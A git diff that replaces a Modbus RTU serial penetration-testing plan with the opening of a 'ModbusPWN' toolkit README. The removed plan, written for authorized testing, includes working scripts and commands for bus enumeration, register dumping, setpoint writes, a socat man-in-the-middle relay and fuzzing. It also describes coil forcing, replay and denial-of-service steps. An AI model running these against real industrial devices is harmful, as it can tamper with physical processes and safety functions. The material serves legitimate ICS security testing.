@@ -1,890 +1,470 @@
-# Modbus RTU / Serial (RS-485 / RS-232) — Penetration Testing Plan
+<div align="center">
 
+<a href="https://github.com/Shadow7726/Modbus-Pentest-Toolkit">
+  <img src=".github/banner.svg" alt="ModbusPWN Banner" width="100%"/>
+</a>
 
-**Authorization**: Authorized security research — physical access to target
-device and explicit permission to test.
+<br/>
+<br/>
 
----
+[![Python](https://img.shields.io/badge/Python-3.8%2B-3776AB?style=for-the-badge&logo=python&logoColor=white)](https://python.org)
+[![License](https://img.shields.io/badge/License-MIT-green?style=for-the-badge&logo=opensourceinitiative&logoColor=white)](LICENSE)
+[![Modbus](https://img.shields.io/badge/Modbus-TCP%20%7C%20RTU-ee5a24?style=for-the-badge&logo=data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCI+PHBhdGggZD0iTTMgM2gxOHYxOEgzeiIgZmlsbD0ibm9uZSIgc3Ryb2tlPSIjZmZmIiBzdHJva2Utd2lkdGg9IjIiLz48cGF0aCBkPSJNNyA3aDEwdjEwSDd6IiBmaWxsPSIjZmZmIiBvcGFjaXR5PSIuMyIvPjwvc3ZnPg==)](https://modbus.org)
+[![Platform](https://img.shields.io/badge/Platform-Kali%20%7C%20Linux-557C94?style=for-the-badge&logo=kalilinux&logoColor=white)](#installation)
+[![ICS](https://img.shields.io/badge/ICS%2FSCADA-Security-critical?style=for-the-badge&logo=data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCI+PHBhdGggZD0iTTEyIDJMNCAxOGgxNnoiIGZpbGw9IiNmZmYiLz48L3N2Zz4=&color=dc3545)](#legal-disclaimer)
 
-## 1  Attack Surface Overview
+[![MITRE ATT&CK](https://img.shields.io/badge/MITRE%20ATT%26CK-ICS-blue?style=flat-square&logo=data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCI+PGNpcmNsZSBjeD0iMTIiIGN5PSIxMiIgcj0iMTAiIGZpbGw9Im5vbmUiIHN0cm9rZT0iI2ZmZiIgc3Ryb2tlLXdpZHRoPSIyIi8+PC9zdmc+)](https://attack.mitre.org/techniques/ics/)
+[![CVEs](https://img.shields.io/badge/CVEs-30%2B%20Documented-orange?style=flat-square)](#vulnerability-database)
+[![Modules](https://img.shields.io/badge/Attack%20Modules-10-red?style=flat-square)](#-modbuspwn--attack-framework)
+[![pymodbus](https://img.shields.io/badge/pymodbus-3.6%2B-00979D?style=flat-square)](https://pypi.org/project/pymodbus/)
+[![scapy](https://img.shields.io/badge/scapy-2.5%2B-2C2D72?style=flat-square)](https://scapy.net/)
 
-| Layer | Surface | Risk |
-|-------|---------|------|
-| Physical | RS-485/RS-232 bus, service port connector | Tap, inject, MitM |
-| Data-link | Modbus RTU framing (address + function + data + CRC-16) | Spoofing, replay |
-| Application | Modbus function codes (FC 01-06, 15-16, 23, 43, vendor 65-72, 100-110) | Unauthorized read/write, coil forcing |
-| Service layer | Firmware upload, data-log download, parameter write | Code execution, config tampering |
-| Authentication | Typically none (unit ID only) or weak vendor password | Full bypass |
+<br/>
 
-### Key Modbus RTU Characteristics
-- No encryption, no authentication by default in the protocol spec
-- Master/slave (client/server) — single master on serial bus
-- Address space: Unit ID 1-247 (0 = broadcast, 248-255 reserved)
-- CRC-16 (Modibus) error detection only — not integrity protection
-- Baud rates typically 9600 / 19200 / 38400 / 115200
+**The most comprehensive open-source Modbus security research toolkit.**<br/>
+Protocol documentation · Vulnerability database · Automated attack framework · Pentest methodology
 
----
+<br/>
 
-## 2  Hardware & Lab Setup
+[Get Started](#-quick-start) · [Documentation](#-documentation) · [Attack Scripts](#-modbuspwn--attack-framework) · [CVE Database](#vulnerability-database) · [Pentest Plan](#pentest-methodology)
 
-### 2.1  Required Hardware
-
-| Item | Purpose | Example |
-|------|---------|---------|
-| USB-to-RS485 adapter | Bus access | FTDI FT232-based, Waveshare USB-RS485 |
-| USB-to-RS232 adapter | Direct serial | FTDI FT232RL, Prolific PL2303 |
-| RS485-to-RS232 converter | Level conversion | MAX485-based module |
-| Logic analyzer | Signal capture & timing | Saleae Logic 8 / DSLogic Plus |
-| Bus pirate / Bus Auditor | Multi-protocol probing | Dangerous Prototypes Bus Pirate v3.6/v5 |
-| Oscilloscope | Signal quality, glitching | Rigol DS1054Z |
-| Y-splitter / breakout board | Passive tap on 2-wire RS-485 | Custom or SparkFun BOB |
-| Null modem adapter | RS-232 crossover | DB9 F-F null modem |
-| Terminal block breakout | Pin access on screw terminals | Generic DIN-rail terminal |
-
-### 2.2  Wiring Configurations
-
-```
-RS-485 (2-wire half-duplex, typical for Modbus RTU):
-  A (D-) ───┬─── Target Device
-  B (D+) ───┤
-  GND    ───┘
-             │
-         Tap Point ──── USB-RS485 Adapter ──── Kali
-
-RS-232 (direct point-to-point):
-  TXD ──────── RXD  (cross)
-  RXD ──────── TXD  (cross)
-  GND ──────── GND
-```
-
-### 2.3  Software Tools Matrix
-
-| Tool | Platform | Purpose | Install |
-|------|----------|---------|---------|
-| **modbus-cli** | Python | Quick register reads/writes | `pip install modbus-cli` |
-| **pymodbus** | Python lib | Full Modbus stack, scripting | `pip install pymodbus` |
-| **mbtget** | Linux | Lightweight CLI Modbus client | `apt install mbtget` or build from source |
-| **modpoll** | Linux/Win | Industrial Modbus master/poller | proconX free download |
-| **CAS Modbus Scanner** | Windows | GUI scanner, function code enum | Free download |
-| **QModMaster** | Linux/Win | GUI Modbus master with logging | `apt install qmodmaster` |
-| **Wireshark + dissector** | Linux/Win | Serial capture (via socat pipe) | Built-in Modbus dissector |
-| **socat** | Linux | Serial port relay, logging, MitM | `apt install socat` |
-| **minicom / picocom** | Linux | Raw serial terminal | `apt install minicom picocom` |
-| **scapy** (+ modbus layer) | Python | Packet crafting | `pip install scapy` |
-| **smod** | Python | Modbus pentesting framework | GitHub: theralfbrown/smod-1 |
-| **Metasploit** | Kali | Modbus modules | Pre-installed |
-| **mfat** (Modbus Fuzzer) | Python | Protocol fuzzing | GitHub: 0xICF/mfat |
-| **boofuzz** | Python | Generic protocol fuzzer | `pip install boofuzz` |
-| **AFL / AFL++** | Linux | Coverage-guided fuzzing | `apt install afl++` |
-| **baudrate.py** | Python | Auto-detect baud rate | GitHub: devttys0/baudrate |
-| **SerialTool** | Linux/Win | Serial port sniffer/analyzer | Various |
-| **sigrok / PulseView** | Linux | Logic analyzer frontend | `apt install sigrok pulseview` |
-| **Bus Pirate firmware** | Embedded | Interactive bus probing | dangerousprototypes.com |
+<br/>
 
 ---
 
-## 3  Test Cases
+</div>
 
-### PHASE 0 — Reconnaissance & Bus Enumeration
+<br/>
 
-#### TC-0.1  Physical Port Identification
-- **Objective**: Locate and document all serial/RS-485 service ports
-- **Method**: Visual inspection, board photography, trace following, connector pinout identification
-- **Tools**: Multimeter, oscilloscope, magnifying glass
-- **Steps**:
-  1. Identify connector type (DB9, RJ45, JST, screw terminal, proprietary)
-  2. Map pinout — measure voltage levels to distinguish RS-232 (±3-15V) vs RS-485 (differential ±1.5-6V) vs TTL (0-3.3/5V)
-  3. Identify TX/RX/A/B/GND pins with oscilloscope during active communication
-  4. Check for bias/termination resistors on RS-485 bus
-  5. Document connector location, markings, and any silkscreen labels
-- **Expected Finding**: Port type, pinout, voltage levels, bus topology
+## Overview
 
-#### TC-0.2  Baud Rate & Serial Parameter Detection
-- **Objective**: Determine serial communication parameters
-- **Tools**: `baudrate.py`, oscilloscope, logic analyzer, `picocom`
-- **Steps**:
-  1. Capture signal with logic analyzer during known activity (power-on, service tool connect)
-  2. Use `baudrate.py` for automated detection: `python baudrate.py -p /dev/ttyUSB0`
-  3. Try common Modbus baud rates: 9600, 19200, 38400, 57600, 115200
-  4. Try common frame configs: 8N1, 8E1, 8O1, 8N2 (Modbus spec requires 8E1 or 8N2 but many use 8N1)
-  5. Verify with picocom: `picocom -b 19200 -d 8 -p n -f n /dev/ttyUSB0`
-  6. Send Modbus identity request (FC 43/14) at each rate, check for valid CRC in response
-- **Pass Criteria**: Parameters identified; communication established
+This repository provides everything needed for authorized Modbus security assessments — from understanding the protocol to exploiting its design flaws. Built for ICS/SCADA security researchers, pentesters, and red teamers.
 
-#### TC-0.3  Unit ID / Slave Address Enumeration
-- **Objective**: Discover all responding Modbus slave addresses on the bus
-- **Tools**: `pymodbus`, custom script, `smod`
-- **Script**:
-```python
-#!/usr/bin/env python3 -I
-"""Enumerate Modbus RTU slave addresses."""
-from pymodbus.client import ModbusSerialClient
-import sys
+<table>
+<tr>
+<td width="50%">
 
-client = ModbusSerialClient(
-    port='/dev/ttyUSB0',
-    baudrate=19200,
-    parity='N',
-    stopbits=1,
-    bytesize=8,
-    timeout=0.5
-)
-client.connect()
+**What's Inside**
 
-for uid in range(1, 248):
-    try:
-        rr = client.read_holding_registers(0, 1, slave=uid)
-        if not rr.isError():
-            print(f"[+] Unit ID {uid} responded: {rr.registers}")
-        # Also try device identification
-        rr2 = client.execute(
-            client.framer.buildPacket(
-                # FC 43 / MEI 14 — Read Device Identification
-                bytes([uid, 0x2B, 0x0E, 0x01, 0x00])
-            )
-        )
-    except Exception:
-        pass
-    sys.stdout.write(f"\rScanning UID {uid}/247...")
-    sys.stdout.flush()
+- Complete Modbus protocol reference (zero to expert)
+- 30+ documented CVEs with exploitation details
+- 10 automated attack modules (TCP + RTU serial)
+- Centralized menu-driven pentest framework
+- 7-phase pentest methodology with 25+ test cases
+- MITRE ATT&CK ICS technique mappings
+- Real-world ICS malware analysis
 
-client.close()
-print("\n[*] Scan complete")
-```
-- **Expected Finding**: List of active slave IDs, device identifiers
+</td>
+<td width="50%">
 
-#### TC-0.4  Function Code Enumeration
-- **Objective**: Determine which Modbus function codes are supported
-- **Tools**: `pymodbus`, custom scanner
-- **Steps**:
-  1. Send each standard FC (1-6, 7-8, 11, 15-16, 17, 20-24, 43) to each discovered UID
-  2. Classify responses: valid reply, exception code (01-06), no response/timeout
-  3. Probe vendor-specific FC range (65-72, 100-110) — these often contain firmware upload, diagnostics, service modes
-  4. Document exception codes — 01 (Illegal Function) = not supported; 02 (Illegal Data Address) = FC supported but address wrong; 03 (Illegal Data Value) = FC supported, address valid, value rejected; 04 (Slave Device Failure) = internal error
-- **Script**:
-```python
-#!/usr/bin/env python3 -I
-"""Enumerate supported Modbus function codes."""
-from pymodbus.client import ModbusSerialClient
-from pymodbus.pdu import ModbusRequest
-from pymodbus.transaction import ModbusRtuFramer
-import struct
+**Key Features**
 
-FUNCTION_CODES = {
-    0x01: "Read Coils",
-    0x02: "Read Discrete Inputs",
-    0x03: "Read Holding Registers",
-    0x04: "Read Input Registers",
-    0x05: "Write Single Coil",
-    0x06: "Write Single Register",
-    0x07: "Read Exception Status",
-    0x08: "Diagnostics",
-    0x0B: "Get Comm Event Counter",
-    0x0C: "Get Comm Event Log",
-    0x0F: "Write Multiple Coils",
-    0x10: "Write Multiple Registers",
-    0x11: "Report Slave ID",
-    0x14: "Read File Record",
-    0x15: "Write File Record",
-    0x16: "Mask Write Register",
-    0x17: "Read/Write Multiple Registers",
-    0x18: "Read FIFO Queue",
-    0x2B: "Encapsulated Interface Transport (MEI)",
-}
+- Dual-mode: Modbus TCP (Ethernet) + RTU (Serial RS-485)
+- Every script works standalone AND via centralized menu
+- Full CRC-16/Modbus implementation
+- Session logging for all operations
+- CSV export for register/coil dumps
+- Serial-to-TCP bridge support (mbusd, socat, ser2net)
 
-# Add vendor-specific ranges
-for fc in range(65, 73):
-    FUNCTION_CODES[fc] = f"Vendor FC {fc}"
-for fc in range(100, 111):
-    FUNCTION_CODES[fc] = f"Vendor FC {fc}"
+</td>
+</tr>
+</table>
 
-EXCEPTION_CODES = {
-    0x01: "ILLEGAL FUNCTION",
-    0x02: "ILLEGAL DATA ADDRESS",
-    0x03: "ILLEGAL DATA VALUE",
-    0x04: "SLAVE DEVICE FAILURE",
-    0x05: "ACKNOWLEDGE",
-    0x06: "SLAVE DEVICE BUSY",
-    0x08: "MEMORY PARITY ERROR",
-    0x0A: "GATEWAY PATH UNAVAILABLE",
-    0x0B: "GATEWAY TARGET FAILED TO RESPOND",
-}
+<br/>
 
-client = ModbusSerialClient(
-    port='/dev/ttyUSB0', baudrate=19200,
-    parity='N', stopbits=1, bytesize=8, timeout=0.5
-)
-client.connect()
-
-TARGET_UID = 1
-
-for fc, name in sorted(FUNCTION_CODES.items()):
-    try:
-        # Build raw request: UID + FC + minimal valid data
-        raw = bytes([TARGET_UID, fc, 0x00, 0x00, 0x00, 0x01])
-        # Send and capture response
-        resp = client.send(raw)
-        if resp:
-            if resp[1] & 0x80:  # Exception response
-                exc = resp[2] if len(resp) > 2 else 0
-                exc_name = EXCEPTION_CODES.get(exc, f"Unknown({exc:#x})")
-                status = f"EXCEPTION: {exc_name}"
-            else:
-                status = f"SUPPORTED (response {len(resp)} bytes)"
-        else:
-            status = "NO RESPONSE (timeout)"
-    except Exception as e:
-        status = f"ERROR: {e}"
-    print(f"FC {fc:#04x} ({name:40s}) → {status}")
-
-client.close()
-```
-- **Critical Finding**: Vendor-specific FCs often have no access control
-
----
-
-### PHASE 1 — Information Disclosure
-
-#### TC-1.1  Register Map Extraction (Holding Registers)
-- **Objective**: Dump all readable holding registers to map device internals
-- **Tools**: `pymodbus`, `modpoll`
-- **Steps**:
-  1. Sequential read FC 03 from address 0x0000 to 0xFFFF in blocks of 125 registers
-  2. Record all non-zero / non-0xFFFF values with their addresses
-  3. Cross-reference with any available documentation or firmware strings
-  4. `modpoll -m rtu -a 1 -r 1 -c 125 -t 4 -b 19200 -p none /dev/ttyUSB0`
-  5. Repeat for Input Registers (FC 04), Coils (FC 01), Discrete Inputs (FC 02)
-- **Script**:
-```python
-#!/usr/bin/env python3 -I
-"""Dump all Modbus holding registers."""
-from pymodbus.client import ModbusSerialClient
-import csv, time
-
-client = ModbusSerialClient(
-    port='/dev/ttyUSB0', baudrate=19200,
-    parity='N', stopbits=1, bytesize=8, timeout=1
-)
-client.connect()
-
-UID = 1
-BLOCK = 125
-results = []
-
-for start in range(0, 65536, BLOCK):
-    try:
-        rr = client.read_holding_registers(start, min(BLOCK, 65536 - start), slave=UID)
-        if not rr.isError():
-            for i, val in enumerate(rr.registers):
-                if val != 0 and val != 0xFFFF:
-                    addr = start + i
-                    results.append({
-                        'address': addr,
-                        'hex_addr': f'0x{addr:04X}',
-                        'value': val,
-                        'hex_value': f'0x{val:04X}',
-                        'ascii': ''.join(chr(b) if 32 <= b < 127 else '.'
-                                         for b in val.to_bytes(2, 'big'))
-                    })
-    except Exception:
-        pass
-    time.sleep(0.05)  # bus cooldown
-
-with open('register_dump.csv', 'w', newline='') as f:
-    w = csv.DictWriter(f, fieldnames=['address','hex_addr','value','hex_value','ascii'])
-    w.writeheader()
-    w.writerows(results)
-
-print(f"[*] Dumped {len(results)} non-trivial registers to register_dump.csv")
-client.close()
-```
-- **Expected Finding**: Sensor values, setpoints, configuration, firmware version, serial numbers, operational counters, potentially passwords/keys stored in registers
-
-#### TC-1.2  Device Identification (FC 43 / MEI 14)
-- **Objective**: Extract vendor name, product code, firmware version
-- **Tools**: `pymodbus`
-- **Steps**:
-  1. Send Read Device Identification (FC 0x2B, MEI type 0x0E)
-  2. Request all three conformity levels: Basic (0x01), Regular (0x02), Extended (0x03)
-  3. Object IDs: 0x00=VendorName, 0x01=ProductCode, 0x02=MajorMinorRevision, 0x03=VendorUrl, 0x04=ProductName, 0x05=ModelName, 0x06=UserApplicationName
-- **Expected Finding**: Device identity, firmware version for CVE lookup
-
-#### TC-1.3  Report Slave ID (FC 17)
-- **Objective**: Extract slave device identification data
-- **Tools**: `pymodbus`, raw serial
-- **Steps**:
-  1. Send FC 0x11 to target UID
-  2. Parse response: slave ID, run indicator status, additional vendor data
-  3. Additional data often contains model numbers, serial numbers, build info
-- **Expected Finding**: Device-specific identification not in standard registers
-
-#### TC-1.4  Diagnostics Sub-function Enumeration (FC 08)
-- **Objective**: Probe all diagnostics sub-functions
-- **Tools**: `pymodbus`, custom script
-- **Sub-functions to test**:
-  - 0x00: Return Query Data (echo)
-  - 0x01: Restart Communications Option
-  - 0x02: Return Diagnostic Register
-  - 0x03: Change ASCII Input Delimiter
-  - 0x04: Force Listen Only Mode ← **HIGH IMPACT: takes slave off bus**
-  - 0x0A: Clear Counters and Diagnostic Register
-  - 0x0B-0x12: Various bus counters
-  - Vendor sub-functions (0xFF00+)
-- **Expected Finding**: Available diagnostic capabilities, counter data for bus analysis
-
-#### TC-1.5  Communication Event Log (FC 0x0C)
-- **Objective**: Read the communication event log to understand bus history
-- **Steps**: Send FC 0x0C, parse status, event count, message count, event bytes
-- **Expected Finding**: Prior communication patterns, error history
-
-#### TC-1.6  Data Log / File Record Extraction (FC 20)
-- **Objective**: Read file records (data logs, configuration files stored on device)
-- **Tools**: `pymodbus`
-- **Steps**:
-  1. Enumerate file numbers (0x0001-0xFFFF) with single-record reads
-  2. For each responding file, dump all records
-  3. Analyze extracted data for: temperature logs, alarm history, GPS tracks, operational data, configuration, calibration data
-- **Expected Finding**: Historical operational data, configuration dumps
-
----
-
-### PHASE 2 — Authentication & Access Control Testing
-
-#### TC-2.1  Unauthenticated Function Code Access
-- **Objective**: Verify whether any access control exists on destructive FCs
-- **Steps**:
-  1. Without any prior authentication exchange, attempt:
-     - FC 05 (Write Single Coil) — write 0xFF00 then 0x0000 to known coil
-     - FC 06 (Write Single Register) — write to known holding register
-     - FC 15 (Write Multiple Coils)
-     - FC 16 (Write Multiple Registers)
-     - FC 0x15 (Write File Record)
-     - Vendor FCs for firmware upload, parameter write
-  2. Compare behavior to authenticated session (via WinTrac)
-- **Expected Finding**: Most Modbus implementations have zero authentication — any bus participant can write
-
-#### TC-2.2  Vendor Authentication Protocol Reverse-Engineering
-- **Objective**: If a proprietary auth handshake exists (e.g., WinTrac login sequence), capture and analyze it
-- **Tools**: `socat` (MitM), logic analyzer, Wireshark
-- **MitM setup with socat**:
-```bash
-# Create a MitM relay with full logging
-socat -v -x \
-  /dev/ttyUSB0,raw,echo=0,b19200,cs8,parenb=0,cstopb=0 \
-  /dev/ttyUSB1,raw,echo=0,b19200,cs8,parenb=0,cstopb=0 \
-  2>&1 | tee modbus_capture.log
-```
-- **Steps**:
-  1. Set up socat relay between WinTrac PC and target device
-  2. Capture full session: connection → authentication → operations → disconnect
-  3. Identify any challenge/response, password, or token exchange
-  4. Look for: static passwords, predictable challenges, cleartext credentials, session tokens
-  5. Analyze whether auth state is per-session, per-FC, or per-register-range
-  6. Test replaying captured auth sequence
-- **Expected Finding**: Static password or no auth; auth sequence replayable
-
-#### TC-2.3  Broadcast Address Abuse (UID 0)
-- **Objective**: Test if broadcast writes bypass per-device access controls
-- **Steps**:
-  1. Send FC 05/06/15/16 with Unit ID 0 (broadcast)
-  2. Verify if all devices on bus accept the write
-  3. No response is expected (broadcast), so read back values to confirm
-- **Impact**: Mass configuration change on entire bus
-
-#### TC-2.4  Unit ID Spoofing
-- **Objective**: Determine if the device validates the source or just the destination UID
-- **Steps**:
-  1. Send valid requests using all 247 possible UIDs
-  2. Check if any UID has elevated privileges
-  3. Test if service-tool UID (often 0 or 254) grants special access
-- **Expected Finding**: No source authentication in Modbus RTU — any device can claim any UID
-
----
-
-### PHASE 3 — Injection & Manipulation
-
-#### TC-3.1  Register Value Manipulation (Setpoint Tampering)
-- **Objective**: Write arbitrary values to critical operational registers
-- **Tools**: `pymodbus`, `modbus-cli`
-- **Steps**:
-  1. From Phase 1 register dump, identify safety-critical registers (temperature setpoints, alarm thresholds, operational limits, timers)
-  2. Read current value, write modified value, verify change
-  3. Test boundary values: 0x0000, 0x7FFF, 0xFFFF, negative values (0x8000+)
-  4. Document which registers accept arbitrary values vs which validate input
-- **Example**:
-```python
-#!/usr/bin/env python3 -I
-"""Test register write access and input validation."""
-from pymodbus.client import ModbusSerialClient
-
-client = ModbusSerialClient(
-    port='/dev/ttyUSB0', baudrate=19200,
-    parity='N', stopbits=1, bytesize=8, timeout=1
-)
-client.connect()
-
-UID = 1
-TARGET_REG = 100  # Example setpoint register
-
-# Read original value
-orig = client.read_holding_registers(TARGET_REG, 1, slave=UID)
-print(f"Original value at reg {TARGET_REG}: {orig.registers[0]:#06x}")
-
-# Test writes
-test_values = [0x0000, 0x0001, 0x7FFF, 0x8000, 0xFFFE, 0xFFFF]
-for val in test_values:
-    wr = client.write_register(TARGET_REG, val, slave=UID)
-    rd = client.read_holding_registers(TARGET_REG, 1, slave=UID)
-    actual = rd.registers[0] if not rd.isError() else "READ_ERR"
-    accepted = "ACCEPTED" if actual == val else f"REJECTED (got {actual:#06x})"
-    print(f"  Write {val:#06x} → {accepted}")
-
-# Restore original
-client.write_register(TARGET_REG, orig.registers[0], slave=UID)
-print(f"Restored to {orig.registers[0]:#06x}")
-client.close()
-```
-- **Impact**: Safety setpoint override, operational disruption
-
-#### TC-3.2  Coil Forcing (Digital Output Manipulation)
-- **Objective**: Force digital outputs (relays, actuators) on/off
-- **Steps**:
-  1. Enumerate coils with FC 01 (read) across full address range
-  2. Toggle individual coils with FC 05 (0xFF00=ON, 0x0000=OFF)
-  3. Force multiple coils with FC 15
-  4. Identify coils controlling: compressor, fans, heaters, valves, alarms, indicators
-- **Impact**: Direct physical actuation — safety critical
-
-#### TC-3.3  Replay Attack
-- **Objective**: Capture and replay a valid Modbus transaction
-- **Tools**: `socat`, `pymodbus`, logic analyzer
-- **Steps**:
-  1. Capture a legitimate write transaction (e.g., WinTrac setting a parameter)
-  2. Extract raw bytes including CRC
-  3. Replay exact bytes at a later time
-  4. Verify if the device accepts the replayed command
-  5. Test replay of: config changes, firmware upload initiation, data-log clear
-- **Expected Finding**: 100% replay success — Modbus RTU has no sequence numbers, timestamps, or nonces
-
-#### TC-3.4  Man-in-the-Middle Modification
-- **Objective**: Intercept and modify Modbus frames in transit on the bus
-- **Tools**: `socat` relay with inline modification script
-- **Setup**:
-```bash
-# MitM with on-the-fly modification via Python relay
-socat /dev/ttyUSB0,raw,echo=0,b19200 \
-  EXEC:"python3 -I modbus_mitm.py /dev/ttyUSB1"
-```
-- **modbus_mitm.py** capabilities:
-  1. Pass-through with logging (passive tap mode)
-  2. Modify register values in responses (sensor spoofing)
-  3. Modify register values in requests (setpoint override)
-  4. Inject additional commands between legitimate traffic
-  5. Drop specific frames (selective DoS)
-  6. Modify CRC to cause communication errors
-- **Impact**: Invisible manipulation of all bus traffic
-
-#### TC-3.5  Firmware Upload Path Analysis
-- **Objective**: Identify and test the firmware upload mechanism
-- **Steps**:
-  1. Capture a WinTrac firmware update session via socat MitM
-  2. Identify the protocol: FC 15 (Write File Record), vendor-specific FC, or raw binary transfer
-  3. Document the sequence: initiation handshake → block transfer → verification → activation
-  4. Test: upload without auth, upload with modified binary, upload with invalid checksum
-  5. Check for: signature verification, CRC-only validation, no validation
-  6. Test partial upload / interrupted upload recovery behavior
-- **Impact**: Arbitrary code execution if firmware validation is weak
-
----
-
-### PHASE 4 — Denial of Service
-
-#### TC-4.1  Force Listen Only Mode (FC 08, Sub 04)
-- **Objective**: Take the slave device off the Modbus bus
-- **Tools**: `pymodbus`
-- **Steps**:
-  1. Send FC 08 with sub-function 0x0004 (Force Listen Only Mode)
-  2. Verify device stops responding to all Modbus queries
-  3. Document recovery method (power cycle? restart command? timeout?)
-- **Impact**: Device becomes unreachable via Modbus — requires physical intervention
-
-#### TC-4.2  Restart Communications (FC 08, Sub 01)
-- **Objective**: Force device communication restart
-- **Steps**:
-  1. Send FC 08, sub-function 0x0001 with data 0xFF00 (clear event log) or 0x0000 (keep log)
-  2. Observe device behavior during restart
-  3. Test rapid repeated restarts
-- **Impact**: Communication disruption, potential state corruption
-
-#### TC-4.3  Bus Flooding
-- **Objective**: Overwhelm the serial bus with traffic
-- **Tools**: Custom script, raw serial
-- **Steps**:
-  1. Send continuous FC 03 reads at maximum bus speed (no inter-frame gap)
-  2. Send broadcast writes (UID 0) continuously
-  3. Send malformed frames to cause CRC errors
-  4. Measure: response degradation, dropped frames, device behavior
-  5. Test with valid vs invalid frames vs random bytes
-- **Impact**: Legitimate master cannot communicate with slaves
-
-#### TC-4.4  Slave Address Collision
-- **Objective**: Spoof responses to cause bus contention
-- **Tools**: Second USB-RS485 adapter, custom script
-- **Steps**:
-  1. Configure attacker adapter as a fake slave with same UID as target
-  2. Race to respond before legitimate slave
-  3. Send conflicting data in responses
-- **Impact**: Data corruption, communication failure, master confusion
-
----
-
-### PHASE 5 — Fuzzing & Robustness
-
-#### TC-5.1  Protocol Fuzzing — Function Code
-- **Objective**: Send malformed/unexpected function codes and data
-- **Tools**: `boofuzz`, `mfat`, custom script
-- **boofuzz setup**:
-```python
-#!/usr/bin/env python3 -I
-"""Modbus RTU serial fuzzer using boofuzz."""
-from boofuzz import *
-import serial, struct
-
-def crc16_modbus(data):
-    crc = 0xFFFF
-    for byte in data:
-        crc ^= byte
-        for _ in range(8):
-            if crc & 0x0001:
-                crc = (crc >> 1) ^ 0xA001
-            else:
-                crc >>= 1
-    return struct.pack('<H', crc)
-
-class ModbusRTUConnection(ITargetConnection):
-    def __init__(self, port, baudrate=19200):
-        self.port = port
-        self.baudrate = baudrate
-        self.ser = None
-
-    def open(self):
-        self.ser = serial.Serial(self.port, self.baudrate, timeout=1)
-
-    def close(self):
-        if self.ser:
-            self.ser.close()
-
-    def send(self, data):
-        frame = data + crc16_modbus(data)
-        self.ser.write(frame)
-
-    def recv(self, max_bytes=256):
-        return self.ser.read(max_bytes)
-
-session = Session(
-    target=Target(connection=ModbusRTUConnection("/dev/ttyUSB0", 19200)),
-    sleep_time=0.1
-)
-
-# Fuzz FC 03 (Read Holding Registers)
-s_initialize("read_holding")
-s_byte(0x01, name="uid", fuzzable=False)      # Unit ID
-s_byte(0x03, name="fc", fuzzable=True)         # Function code
-s_word(0x0000, name="start_addr", fuzzable=True, endian=">")
-s_word(0x0001, name="quantity", fuzzable=True, endian=">")
-
-# Fuzz FC 06 (Write Single Register)
-s_initialize("write_single")
-s_byte(0x01, name="uid", fuzzable=False)
-s_byte(0x06, name="fc")
-s_word(0x0000, name="addr", fuzzable=True, endian=">")
-s_word(0x0000, name="value", fuzzable=True, endian=">")
-
-# Fuzz FC 16 (Write Multiple Registers)
-s_initialize("write_multiple")
-s_byte(0x01, name="uid", fuzzable=False)
-s_byte(0x10, name="fc")
-s_word(0x0000, name="start_addr", fuzzable=True, endian=">")
-s_word(0x0001, name="quantity", fuzzable=True, endian=">")
-s_byte(0x02, name="byte_count", fuzzable=True)
-s_random(b"\x00\x00", min_length=0, max_length=250, name="data")
-
-session.connect(s_get("read_holding"))
-session.connect(s_get("write_single"))
-session.connect(s_get("write_multiple"))
-session.fuzz()
-```
-
-#### TC-5.2  Boundary Value Fuzzing
-- **Objective**: Test edge cases in register addresses and values
-- **Test vectors**:
-  - Address: 0x0000, 0x0001, 0x7FFF, 0x8000, 0xFFFE, 0xFFFF
-  - Quantity: 0x0000 (illegal), 0x0001, 0x007D (max=125), 0x007E, 0xFFFF
-  - Byte count mismatches (stated vs actual)
-  - CRC: valid, 0x0000, 0xFFFF, off-by-one, bit-flipped
-  - Frame length: truncated (1 byte), minimum, maximum, oversized
-  - Inter-frame timing: violations of 3.5 character silence (should trigger frame error)
-
-#### TC-5.3  Malformed Frame Injection
-- **Objective**: Test device handling of protocol violations
-- **Test vectors**:
-  1. Frame with valid CRC but truncated data field
-  2. Frame with byte count > actual bytes
-  3. Frame with byte count < actual bytes
-  4. Frame with FC in exception range (0x81-0xFF) sent as request
-  5. Zero-length frame (just CRC)
-  6. Maximum-length frame (256+ bytes, Modbus RTU max PDU = 253 bytes)
-  7. Multiple frames without 3.5-char inter-frame gap
-  8. Frame during response (collision simulation)
-- **Expected Finding**: Crashes, hangs, unexpected state changes, buffer overflows
-
-#### TC-5.4  Timing-Based Fuzzing
-- **Objective**: Exploit timing assumptions in the Modbus RTU protocol
-- **Steps**:
-  1. Send partial frame, wait, send rest (inter-character timeout violation — 1.5 char times)
-  2. Send frames with zero inter-frame delay
-  3. Send frame immediately after receiving response (no turnaround delay)
-  4. Send during slave's response window
-  5. Rapid-fire identical requests
-  6. Slow-drip bytes (one byte per second)
-- **Expected Finding**: State machine confusion, buffer corruption
-
----
-
-### PHASE 6 — Firmware & Data Extraction
-
-#### TC-6.1  Data Log Download Analysis
-- **Objective**: Extract and analyze data logs via the service interface
-- **Steps**:
-  1. Capture WinTrac data-log download session
-  2. Identify protocol: FC 20 (Read File Record), vendor FC, or custom protocol
-  3. Replicate download without WinTrac
-  4. Analyze log format: timestamps, sensor data, alarm events, GPS, operator actions
-  5. Check for sensitive data: location history, operational patterns, maintenance records
-- **Impact**: Information disclosure, operational intelligence
-
-#### TC-6.2  Firmware Extraction via Service Port
-- **Objective**: Read firmware from device via Modbus
-- **Steps**:
-  1. Test FC 20 (Read File Record) across file number range
-  2. Test vendor-specific read FCs
-  3. If firmware upload FC identified, test corresponding download/readback FC
-  4. Memory read via diagnostic sub-functions if available
-  5. Register-based memory window (some devices map flash via register range)
-- **Impact**: Firmware reverse engineering, vulnerability discovery
-
-#### TC-6.3  Configuration Backup Extraction
-- **Objective**: Extract full device configuration
-- **Steps**:
-  1. Dump all holding registers (Phase 1 results)
-  2. Dump all file records
-  3. Test vendor-specific "backup" or "export" function codes
-  4. Compare to WinTrac "save configuration" capture
-- **Impact**: Configuration cloning, parameter disclosure
-
----
-
-### PHASE 7 — Advanced Attacks
-
